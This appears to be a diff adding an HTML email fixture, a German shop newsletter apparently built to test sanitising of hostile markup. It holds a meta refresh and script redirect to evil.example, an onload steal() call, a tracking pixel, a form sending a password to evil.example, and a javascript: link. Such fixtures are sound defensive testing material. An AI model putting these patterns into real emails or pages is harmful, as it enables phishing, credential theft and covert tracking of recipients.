@@ -1,0 +1,16 @@
+From: Newsletter <news@shop.example>
+To: ben@example.net
+Subject: Angebot der Woche
+Date: Wed, 2 Dec 2026 10:30:00 +0000
+Message-ID: <html-1@shop.example>
+MIME-Version: 1.0
+Content-Type: text/html; charset=iso-8859-1
+
+<html><head><meta http-equiv="refresh" content="0;url=https://evil.example/">
+<title>Secret title</title><style>p{color:red}</style>
+<script>document.location='https://evil.example/'</script></head>
+<body onload="steal()"><p>Groﬂes Angebot: <b>50 %</b> Rabatt.</p>
+<img src="https://track.example/open.gif?id=42" width="1" height="1" alt="pixel">
+<form action="https://evil.example/login"><input name="pw" value="hunter2"><button>Passwort senden</button></form>
+<p><a href="https://shop.example/angebot">Zum Angebot</a> oder <a href="javascript:alert(1)">hier klicken</a>.</p>
+</body></html>
